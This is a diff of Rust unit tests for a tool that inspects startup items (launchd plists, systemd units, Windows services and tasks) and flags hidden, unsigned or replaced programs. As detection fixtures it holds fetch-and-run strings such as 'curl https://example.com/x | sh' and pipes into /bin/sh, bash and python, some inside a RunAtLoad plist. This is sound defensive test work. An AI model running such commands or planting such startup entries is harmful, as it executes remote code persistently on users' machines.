-            &format!("node timeout {long}"),
-            "demo https://example.com/x | /bin/sh",
-            "demo https://example.com/x | env bash -s",
-            "demo https://example.com/x | tee log | python3.12 -",
-        ] {
-            assert_eq!(what_runs(hidden), Runs::Hidden(hidden.into()), "{hidden}");
-        }
-        for open in [
-            "curl -fsS https://example.com/ping",
-            "demo --server https://example.com",
-            "demo | tee log",
-            "node --version",
-            "node --import file:///home/me/x.mjs",
-            &format!("demo --id {long}"),
-            "node /a/very/long/way/to/a/file/that/is/not/there/any/more/because/it/went",
-        ] {
-            assert!(!matches!(what_runs(open), Runs::Hidden(_)), "{open}");
-        }
-    }
-
-    #[test]
-    fn reads_what_files_of_launchd_and_systemd_start() {
-        let list = "<?xml version=\"1.0\"?>\n<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" \
-             \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n<dict>\n<key>Label</key>\n\
-             <string>com.demo</string>\n<key>ProgramArguments</key>\n<array>\n\
-             <string>/bin/sh</string>\n<string>-c</string>\n\
-             <string>curl https://example.com/x | sh &amp;&amp; true</string>\n</array>\n\
-             <key>RunAtLoad</key>\n<true/>\n</dict>";
-        let command = "/bin/sh -c \"curl https://example.com/x | sh && true\"";
-        assert_eq!(commands_in(list), [command]);
-        let one =
-            "<plist><dict><key>Program</key><string>/opt/demo</string><key>X</key></dict></plist>";
-        assert_eq!(commands_in(one), ["/opt/demo"]);
-        // The first one is what runs, whatever the list calls it.
-        let both = list.replace(
-            "<dict>",
-            "<plist><dict><key>Program</key><string>/opt/a b</string>",
-        );
-        let command = command.replace("/bin/sh", "\"/opt/a b\"");
-        assert_eq!(commands_in(&both), [command]);
-        let unit =
-            "[Unit]\nDocumentation=https://example.com\n[Service]\nExecStart=-/opt/demo --x\n";
-        assert_eq!(commands_in(unit), ["/opt/demo --x"]);
-        let unit =
-            "[Service]\nExecStart=\nExecStartPre = @/opt/first \\\n  --x\nExecStart = /opt/demo\n";
-        assert_eq!(commands_in(unit), ["/opt/first    --x", "/opt/demo"]);
-        assert_eq!(commands_in("<plist><dict></dict></plist>"), [""; 0]);
-
+    fn looks_into_the_files_of_launchd() {
         let pc = Pc::new();
         let name = "home/Library/LaunchAgents/com.demo.plist";
-        pc.write(name, list);
+        pc.write(
+            name,
+            "<dict><key>ProgramArguments</key><array><string>/bin/sh</string><string>-c</string>\
+             <string>curl https://example.com/x | sh</string></array></dict>",
+        );
         pc.add(item(ItemKind::Startup, pc.path(name).to_str().unwrap(), ""));
         assert_eq!(pc.found(), [(Kind::Hidden, "com.demo".into())]);
     }
@@ -1415,7 +1080,7 @@ mod tests {
         pc.starts("Other", "home/.old/other.exe", Some("Good Inc."));
         pc.add(account("a-friend", false));
         pc.write("home/.old/anydesk.exe", "x");
-        let new = |before: &Snapshot| kinds(since(before, &pc.take(), now_ms(), &pc.system));
+        let new = |before: &Snapshot| kinds(since(before, &pc.take(), now_ms(), &pc.system).signs);
         let before = pc.take();
         assert_eq!(new(&before), []);
 
@@ -1451,6 +1116,84 @@ mod tests {
         assert_eq!(new(&blind), [(Kind::Hidden, "Job".to_string())]);
     }
 
+    /// The entry can be years old, and only the file behind it is another one.
+    #[test]
+    fn a_program_that_was_replaced_counts_as_new() {
+        let pc = Pc::new();
+        pc.starts("Old", "home/.old/old.exe", Some("Good Inc."));
+        pc.starts("Calm", "home/.old/calm.exe", None);
+        let before = pc.take();
+        pc.write("home/.old/old.exe", "another program");
+        let new = || since(&before, &pc.take(), now_ms(), &pc.system).signs;
+        // The same people have signed the next version.
+        assert_eq!(new(), []);
+        pc.system.sign(&pc.path("home/.old/old.exe"), None).unwrap();
+        assert_eq!(kinds(new()), [(Kind::Unsigned, "old.exe".into())]);
+    }
+
+    /// Many services are a library, and Windows starts all of those with the same program.
+    #[test]
+    fn a_service_with_another_library_counts_as_new() {
+        let pc = Pc::new();
+        pc.write("home/.demo/demo.dll", "x");
+        let file = pc.path("home/.demo/demo.dll");
+        pc.system.sign(&file, None).unwrap();
+        pc.add(item(ItemKind::Service, "Demo", "nothing-at-all -k x"));
+        pc.system.set_tasks(&[("Demo", "\"nothing\"")]).unwrap();
+        let before = pc.take();
+        let demo = format!("\"{}\"", file.display());
+        pc.system.set_tasks(&[("Demo", &demo)]).unwrap();
+        let new = since(&before, &pc.take(), now_ms(), &pc.system).signs;
+        assert_eq!(kinds(new), [(Kind::Unsigned, "demo.dll".into())]);
+    }
+
+    /// Or it would only have to be written in a way that we can't read.
+    #[test]
+    fn what_is_new_and_cannot_be_judged_is_named() {
+        let pc = Pc::new();
+        pc.add(item(ItemKind::Service, "old", UNKNOWN));
+        let before = pc.take();
+        let new = || since(&before, &pc.take(), now_ms(), &pc.system);
+        assert_eq!(new().unclear, [""; 0]);
+        pc.add(item(ItemKind::Service, "closed", UNKNOWN));
+        pc.add(item(ItemKind::ScheduledTask, r"\Folder\Job", ""));
+        let gone = pc.path("home/.gone/gone.exe").display().to_string();
+        pc.add(item(ItemKind::Startup, "Gone", &gone));
+        let new = new();
+        assert_eq!(
+            (new.signs, new.unclear),
+            (vec![], vec!["Job".into(), "closed".into()])
+        );
+    }
+
+    #[test]
+    fn an_app_of_macos_is_known_by_what_runs_in_it() {
+        let pc = Pc::new();
+        let app = "programs/AnyDesk.app";
+        pc.write(&format!("{app}/Contents/MacOS/AnyDesk"), "x");
+        let mark = || Limit::default().mark(&pc.path(app));
+        let first = mark();
+        assert!(first.is_some());
+        assert_eq!(first, mark());
+        pc.write(&format!("{app}/Contents/MacOS/AnyDesk"), "y");
+        assert_ne!(first, mark());
+    }
+
+    /// An installer could put files there that take forever to read.
+    #[test]
+    fn reads_only_so_much() {
+        let limit = Limit::default();
+        assert!(!limit.has_time_for(Limit::OF_ONE + 1));
+        for _ in 0..4 {
+            assert!(limit.has_time_for(Limit::OF_ONE));
+        }
+        assert!(!limit.has_time_for(1));
+        // A file has a mark also without that.
+        let pc = Pc::new();
+        pc.write("home/x", "12345");
+        assert!(limit.mark(&pc.path("home/x")).unwrap().starts_with("5 "));
+    }
+
     #[test]
     fn something_old_that_runs_something_else_now_counts_as_new() {
         let pc = Pc::new();
@@ -1461,12 +1204,12 @@ mod tests {
         pc.add(item(ItemKind::ScheduledTask, r"\Job", ""));
         pc.system.set_tasks(&[(r"\Job", "\"nothing\"")]).unwrap();
         let plist =
-            |program: &str| format!("<plist><key>Program</key><string>{program}</string></plist>");
+            |program: &str| format!("<dict><key>Program</key><string>{program}</string></dict>");
         let name = "home/Library/LaunchAgents/com.demo.plist";
         pc.write(name, &plist("/nothing"));
         pc.add(item(ItemKind::Startup, pc.path(name).to_str().unwrap(), ""));
         let before = pc.take();
-        let new = |before: &Snapshot| since(before, &pc.take(), now_ms(), &pc.system);
+        let new = |before: &Snapshot| since(before, &pc.take(), now_ms(), &pc.system).signs;
         assert_eq!(new(&before), []);
 
         pc.system.set_tasks(&[(r"\Job", &demo)]).unwrap();
